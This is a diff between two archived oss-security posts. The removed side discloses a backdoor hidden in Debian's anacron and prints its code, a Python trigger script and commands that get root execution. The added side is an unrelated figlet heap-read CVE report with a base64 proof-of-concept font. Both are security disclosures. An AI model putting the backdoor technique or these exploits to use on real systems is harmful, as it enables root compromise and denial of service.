@@ -1,126 +1,134 @@
 X-Archive-Source: openwall-scrape
-X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/24/12
-Message-ID: <CAHe7fjLt4GbuJA3_iifaV3HcXJ7fZVisknayqD_0VQ5Doa+E_A@mail.gmail.com>
-Date: Wed, 23 Dec 2026 23:59:00 -0800
-From: Charlie Schaezlein <cschaez@...gle.com>
+X-Archive-Source-URL: https://www.openwall.com/lists/oss-security/2026/12/24/14
+Message-ID: <CAM4BEOqo0jyX7gHKHjfys8GAhh_nxTSZe-xH_ROetWwMKkSd+g@mail.gmail.com>
+Date: Thu, 24 Dec 2026 15:24:50 +0300
+From: Baran Teyin <baranteyinn@...il.com>
 To: oss-security@...ts.openwall.com
-Cc: Joshua Graham <jpginc@...gle.com>, Anthony Weems <amlw@...gle.com>,  Drew Monroe <drewmonroe@...gle.com>
-Subject: backdoor in upstream anacron since Dec 2025
+Subject: figlet 2.2.5: heap out-of-bounds read in addchar() via crafted FIGfont (.flf) [CVE request]
 Content-Type: text/plain; charset=utf-8
 
-Hello,
+Hi,
 
-During an audit of Debian packages, we discovered a backdoor in anacron
-affecting versions 2.3-46 through 2.3-53. This backdoor allows an attacker
-to run a 4KB payload matching a specific sha256 hash as root. The specific
-payload is unknown, but presumably is a stager that runs additional code.
+I would like to report a heap-based out-of-bounds read in figlet and
+request a CVE. Upstream (github.com/cmatsuoka/figlet) appears
+unmaintained (no commits in ~6 years), so I am disclosing here.
 
-This backdoor was added in
-https://salsa.debian.org/debian/anacron/-/commit/2ae4c0027845700e4ac8a9031c1804a0b318c8eb
-to fix https://bugs.debian.org/cgi-bin/bugreport.cgi?bug=1120956, a bug
-reported by the author of the commit. The bug fix adds support for checking
-the hashes of anacron files, but hides a backdoor in the new code.
-Specifically, in readtab.c, the following error message list was added:
+Product : figlet 2.2.5 (latest release; also current master)
+          Debian src:figlet 2.2.5-3 / 2.2.5-3.1 (bookworm/trixie/sid)
+Type    : heap-buffer-overflow, out-of-bounds read (CWE-125)
+Impact  : crash / denial of service when rendering text with an
+          attacker-supplied FIGfont. Reachable via `figlet -f <font>`
+          and front-ends sharing the format (e.g. toilet) or that let
+          users supply/select fonts.
 
-  static const char * err_msgs[] = {
-    "No error",
-    "%s: number out of range on line %d, skipping",
-    "%s: invalid hash information on line %d, skipping. Use -H to
-generate:\n"
-      "$ anacron -H /usr/sbin/anacron\n"
-      "Hash for anacrontab:\n"
+Root cause
+----------
+Each glyph row is allocated to its own trimmed length:
+  figlet.c:1166  thechar[row] = myalloc(sizeof(outchr)*(STRLEN(outline)+1));
+but the smush amount is derived from the first row / overall glyph width
+  figlet.c:1335  currcharwidth = STRLEN(currchar[0]);
+and applied per row in addchar():
+  figlet.c:1530  STRCAT(outputline[row], currchar[row]+smushamount);
+  figlet.c:1518  (right-to-left path)
+A font whose glyph rows have unequal lengths makes
+`currchar[row]+smushamount` point outside the small per-row buffer, so
+strcat() reads out of bounds.
 
-"AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u",
-    "%s: Unknown named period on line %d, skipping",
-    "Invalid syntax in %s on line %d - skipping this line",
-  };
+Impact / severity
+-----------------
+Out-of-bounds read -> crash (denial of service) when a victim renders
+text with a malicious font. Attack vector: a crafted .flf processed by
+figlet or a service/front-end that accepts user-supplied fonts.
 
-The backdoor adds code to read_tab that checks if a specific
-/tmp/anacron-XXXXXXX file exists and is exactly 4KB. If this check passes,
-the backdoor loads a hidden hash from the error message in env_hash_line
-and calls the new parse_line function to base64 decode the error into a
-sha256 hash.
+Reproduction
+------------
+  git clone https://github.com/cmatsuoka/figlet && cd figlet
+  clang -g -O1 -fsanitize=address \
+    -DDEFAULTFONTDIR='"/usr/share/figlet"' \
+    -DDEFAULTFONTFILE='"standard.flf"' \
+    figlet.c inflate.c zipio.c crc.c utf8.c -o figlet-asan
+  base64 -d > poc.flf <<'EOF'
+<<< ZmxmMmEkIDQgMyAxNCAwIDEwIDAgMTk2C1JtU2xrC0luLTELZWlnbGV0IHJlbGVhc2UgMi4xIC0t
+IDEyIEF1ZyAxOTkzC1Blcm1pc3Npb24gaXMgaGVyZWJ5IGdpdmVuIHRvIG1vZGlmeSB0aGlzIGZv
+bnQsIGFzIGxvbmcgYXNlcQtzdXBwb3J0ZWQgYnkgRklHbGV0IGFuZCBGSUdXaW4uICBNYXkgYWxz
+byBiZSBzbGlnaHRseSBtb2RpZmllZCBmb3IgYmV0dGVyIHVzZAtvZiBuZXcgZnVsbC13aWR0aC9r
+ZXJuL3NtdXNoIGFsdGVybmF0aXZlcywgYnV0QWRlZmF1bHQgb3V0cHV0IGlzIE5PVCBjaGFuZ2Vk
+Lg0KCx8kJFMKICQkUwogJCRAUwogIHwkUwogX3wkUwogXykkUwogICAgQFMKICB8ICkkUwogViBW
+JCBTCiAgICAgIFMKICAgICAgQFMKICBTCiAkUwogJFMKICBffCBffCQgIEBTCiAgIHwkIFMKIChf
+LTwkUwogXyBfLyRTCgogXykgLyQgUwogICAvJCAgUwogXy8gXykkUwogICAgICAgQFMKICAgX3wk
+ICAgUwogICBffCBffCRTCiBcX19fX3wkIFMKICAgICAgICAgQEAKICApJFMKIC8kIFMKICAgIFMK
+ICAgIEBTCiAgIC8kUwogIHwkIFMKICB8JCBTCiBcX1wkQFMKIFwgXCQgQAogICAgfCRACiAgICB8
+JEAKICBfLyQgQEAKIFwgXCAvJCBACiBfICAgX3wkQAogXy8gX1wkIEAKICAgICAgICBAQAogICAg
+fCQgIEAKIF9fIF9ffCRACiAgIF98JCAgQAogICAgICAgIEBACiAgICBACiAgICBACiAgKSRACiAv
+JCBAQAogICAgICAgQAogX19fX3wkQAogICAgICAgQAogICAgICAgQEAKICAgIEAKISAgIEAKIF8p
+JEAKICAgIEBACiAgICAvJEAKICAgLyQgQAogXy8kICBACiAgICAgIEBACiAgICBcJCBACiAgKCAg
+fCRACiBcX18vJCBACiAgICAgICBAQAogXyB8JEAKICAgfCRACiAgX3wkQAogICAgIEBACiBfICAp
+JEAKICAgLyQgQAogX19ffCRACiAgICAgIEBACiBfXyAvJEAKICBfIFwkQAogX19fLyRACiAgICAg
+IEBACiAgfCB8JCBACiBfXyBffCRACiAgIF98JCBACiAgICAgICBAQAogIF9ffCRACiBfXyBcJEAK
+IF9fXy8kQAogICAgICBAQAogICAvJCAgQAogICBfIFwkQAogXF9fXy8kQAogICAgICAgQEAKIF9f
+ICAvJEAKICAgIC8kIEAKICBfLyQgIEAKICAgIN8gIEBACiAgIF8gKSRACiAgIF8gXCRACiBcX19f
+LyRACiAgICAgICBAQAogAAJfX198JEAKIF9fX198JEAKICAgICAgIEBACiBcIFwkIEAKICA+ID4k
+QAogIF8vJCBAAAAQACAgIEBACiBfXyBcJEAKICAgXy8kQAogIF8pJCBACiAgICAgIEBACiAgIF9f
+IFwkIEAKICAvIF9gIHwkQAogIFxfXyxffCRACiBcX19fXy8kIEBACiAgICBcJCAgQAogICBfIFwk
+IEAKIF8vICBfXCRACiAgICAgICAgQEAKICB8JCBACiBfX198JEAKICAgICAgQEAKICAgICB8JEAK
+ICBcICB8JEAKIFxfXy8kIEAKICAgICAgIEBACiAgfCAgLyRACiAgLiA8JCBACiBffFxfXCRACiAg
+ICAgICBAQAogIHwkICAgQAogIHwkICAgQAogX19fX3wkQAogICAgICAgQEAKICAgXCAgfCRACiAg
+fFwvIHwkQAogX3wgIF98JEAKICAgICAgICBAQAogICBcIHwkQAogIC4gIHwkQAogX3xcX3wkQAog
+ICAgICAgQEAKICAgXyBcJCBACiAgKCAgIHwkQAogXF9fXy8kIEAKICAgICAgICBAQAogIF8gXCRA
+CiAgX18vJEAKIF98JCAgQAogICAgICBAQAogICBfIFwkIEAKICAoICAgfCRACiBcX19cX1wkQAog
+ICAgICAgIEBcCiAgXyBcJEAKICAgIC8kQAogX3xfXCRACiAgICAgIEBACiAgIF9ffCRACiBcX18g
+XCRACiBfX19fLyRACiAgICAgICBAQAogX18gX198JEAKICAgICAgfHwkICBACiAgIF98JCAgQAog
+ICAgICAgIEBACiAgfCAgfCRACiAgfCAgfCRACiBcX18vJCBACiAgICAgICBAQAogXCBcICAgLyRA
+CiAgXCBcIC8kIEAKICAgXF8vJCAgQAogICAgICAgICBAQAogXCBcICAgICAgLyRACiAgXCBcIFwg
+IC8kIEAKICAgXF8vXF8vJCAgQAogICAgICAgICAgBABAQAogXCBcICAvJEAKICA+ICA8JCBACiAg
+Xy9cX1wkQGQAICAgICAgIEBACiBcIFwgIC8kQAogIFwgIC8kIEAKICAgX3wkICBACiAgICAgICAg
+QEAKIF9fICAvJEAKICAgIC8kIEAKIF9fX198JEAKICAgICAgIEBACiAgX3wkQAogIHwkIEAKICB8
+JCBACiBfX3wkQEAKIFwgXCQgIEAKICBcIFwkIEAKICAgXF9cJEAKICAgICAgIEBACiBfIHwkQAog
+ICB8JEAgXy8kfCRACiBfX3wkQEAKICBcJCBACiAvXHwkQAogICAgIEAKICAgICBAQAogICAgICAg
+QAogICAgICAgQAogICAgICAgQAogX19fX3wkQEAKICApJEAKIFx8JEAKICAgIEAKICAgIEBACiAg
+ICAgICAgQAogICBfYCB8JEAKLyRACiAgX1xfXCRACiAgICAgICAgXF9fQUFBQUFBQUFBQUFBQUFB
+QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
+QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
+QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
+QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB
+QUFBQUFBQUFBQUFBLF98JEAKICAgICAgICBAQAogIHwkICAgQAogICBfIFwkQAogXy5fAAAAAAog
+ICAgICAgQEAKICAgICAgQAogICBffCRACiBcX198JEAKICAgICAgQEAKICAgICAgfCRACiAgIF9g
+IHwkQAogXF9fLF98JEAKICAgICAgICBAQAogICAgICAgQAogICAtXykkQAogXF9fX3wkQAogICAg
+ICAgQEAKICAgX3wkQAogICBffCRACiBffCQgIEAKICAgICAgQEAKICAgICAgICBACiAgIF9gIHwk
+QAogXF9fLCB9JEAKIF9fX18vJCBAQAogIHwkICAgQAogICAgXCQgQAogX3wgX3wkQAogICAgICAg
+QEAKIF8pJEAKICB8JEAKIF99JEAKICAgIEBACiAgIF8pJEAKICAgIHwkQAogICAgfCRACiBfXy8k
+IEBACiAgfCQgIEAKICB8IC8kQAogX1xfXCRACiAgICAgIEBACiAgfCRACiAgfCRACiBffCRACiAg
+ICBAQAogICAgICAgIEAKICAgYCBcJCBACiBffF98X3wkQAogICBffCRACiAgIHwkIEAKIF9fX3wk
+ICAgICBAQAogICAgICAgQAogICAgXCQgQAogX3wgX3wkQAogICAgICAgQEAKICAgICAgIEAKICAg
+XyBcJEAKIFxfX18vJEAKICAgICAgIEBACiAgICAgICBACiAgIF8gXCRACiAgLl9fLyRACiBffCQg
+ICBAQAogICAgICAgIEAKICAgX2AgfCRAFyBcX18sIHwkQAogICAgIF98JEBACiAgICAgIEAKICAg
+X3wkQAogX3wkICBACiAgICAgIEBACiAgICAgIEAKIChfLTwkX3wkQEAKIF9fXy8kQAogICAgICBA
+QAogIHwkICBACiAgIF98JEAKIFxfX3wkQAogICAgICBAQAogICAgICAgQAogIHwgIHwkQAogXF8s
+X3wkQAogICAgICAgQEAKICAgICAgIEAKIFwgXCAvJEAKICBcXy8kIEAKICAgICAgIEBACiAgICAg
+ICAgICBACiBcIFwgIFwgLyRACiAgXF8vXF8vJCBACiAgICAgICAgICBAQAogICAgICAgQAogXCBc
+IC8kQAogIF9cX1wkQAogICAgICAgQEAKICAgICAgIEAKICB8ICB8JEAKIFxfLCB8JEAKIF9fXy8k
+IEBACiAgICAgIEAKIF8gIC8kQAogX19ffCRACiAgICAgIEBACiAgICAvJEAKIF8gfCQgQAogICB8
+JCBACiAgXF9cJEBACiAgfCRACiAgfCRACiAgfCRACiBffCRAQAogXCBcJCAgQAogICAgfF8kQAog
+ICAgfCQgQAogCiAgICAgQEAKICBcIHwkQAogL1wvJCBACiAgICAgIEAKICAgICAgQEAKIF8pIFxf
+KSRACiAgIF8gXCQgQAogIC8gIF9cJEAKICAgICAgICAAAIB/XykgIF8pJEAKICAgX18gXCRACiBc
+X19fXy8kQAogICAgICAgIEBACiBfKSBfKSRACiAgfCAgfCRACiBcX18vJCBACiAgICAgICBAQAog
+XykgIF8pJEAKICAgX2AgfCRACiBcX18sX3wkQAogICAgICAgIGNACiBfKSBfKSRACiAgIF8gXCRA
+CiBcX19fLyRACiAgICAgICBAQAogXykgXykkQAogIHwgIHwkQAogXF8sX3wkQAogICAgICAgQEAK
+ICAgXyBcJEAKICB8PCA8JEAKICB8X0EvJEAKIF98JCAgIEBACjE2MCAgTk8= >>>
+EOF
+  ./figlet-asan -f poc.flf test
 
-   // in this snippet, line == data
-   if ((r = parse_line(line, &assign, hash)) == -1 && err_val > 0)
-    {
-        snprintf(data, sizeof(data), err_msgs[err_val], anacrontab,
-line_num);
-        xdebug("Invalid env %s", data);
-    }
+ASan output (abridged)
+----------------------
+  ERROR: AddressSanitizer: heap-buffer-overflow READ of size 1
+    #0 strcat
+    #1 addchar figlet.c:1530
+  1 bytes before 8-byte region allocated by:
+    myalloc figlet.c:292 <- readfontchar figlet.c:1166
 
-The env_hash_line function then stores a backdoor job in sen_job_rec, which
-is later copied to first_job_rec in check_hash_env. A change elsewhere in
-main.c hides this job when printing log messages:
+I would like to request a CVE for this issue. Happy to provide more
+detail.
 
-@@ -406,7 +566,7 @@ fake_jobs()
--    while (j < njobs)
-+    while (job_array[j] != &sen_job_rec)
-@@ -421,7 +581,7 @@ explain_intentions()
--    while (j < njobs)
-+    while (job_array[j] != &sen_job_rec)
+Regards,
+Baran Teyin
 
-In launch_job, the backdoor adds a new setup_mail function that calls a new
-message_id_header function that performs the actual hash checking. If the
-tmp file matches the hash embedded in the error message, a "mailer command"
-is created using the contents of this tmp file as the command.
-
-Next, run_job is forked and runs execl on this mailer command, running the
-attacker's payload as root. This only works for a single payload, which
-matches the SHA256 hash of
-d7f2db3b224f3a5fe4365534d3c64bbf893f5329beabd698d3c65fb93964d01d. We cannot
-say what this payload is, but it seems likely this is some stager that
-allows the attacker to run arbitrary code as root.
-
-We tested this locally and confirmed the backdoor works by swapping the
-attacker's hash for our own string that runs "id > /tmp/backdoor". You can
-test this yourself by taking a vulnerable anacron binary and running:
-
-$ cat <<PYEOF > trigger.py
-#!/usr/bin/env python3
-import ctypes, fcntl, os, string, time
-libc = ctypes.CDLL("libc.so.6")
-chars = string.ascii_lowercase + string.ascii_uppercase + string.digits
-payload = b"id > /tmp/backdoor".ljust(4096, b"\0")
-now = int(time.time())
-files = []
-for t in range(now, now + 30):
-  libc.srandom(t)
-  xxxx = ''.join(chars[libc.random() % 62] for _ in range(7))
-  name = "/tmp/anacron-" + xxxx
-  f = open(name, "wb")
-  f.write(payload)
-  f.flush()
-  files.append(f)
-while time.time() < now + 30 and not os.path.exists("/tmp/backdoor"):
-  for f in files: fcntl.lockf(f, fcntl.LOCK_EX)
-  time.sleep(0.08)
-  for f in files: fcntl.lockf(f, fcntl.LOCK_UN)
-  time.sleep(0.015)
-for f in files:
-  f.close()
-  os.unlink(f.name)
-PYEOF
-
-# create patched anacron with our own backdoor string
-$ sed
-'s/AAAAAAABKCDX8ts7Ik86X-Q2VTTTxku_iT9TKb6r1pjTxl-5OWTQHS91c3Ivc2Jpbi9hbmFjcm9u/AAAAAAABKCAteHCmFbxGPKNoj1djcewkj_6tY9JMpsJ5U8Px_EUXNi91c3Ivc2Jpbi9hbmFjcm9u/'
-anacron > anacron.patch
-$ chmod +x anacron.patch
-
-# run the trigger and our patched anacron
-$ python3 trigger.py &
-$ sleep 0.25
-$ sudo ./anacron.patch -d -t /dev/null -S /tmp
-Anacron 2.3 started on 2026-12-23
-Normal exit (0 jobs run)
-$ cat /tmp/backdoor
-uid=0(root) gid=0(root) groups=0(root)
-
-We shared this information with security@...ian.org on December 23, 2026.
-
-Best,
-Charlie
-
-Charlie Schaezlein
-on behalf of Google Security
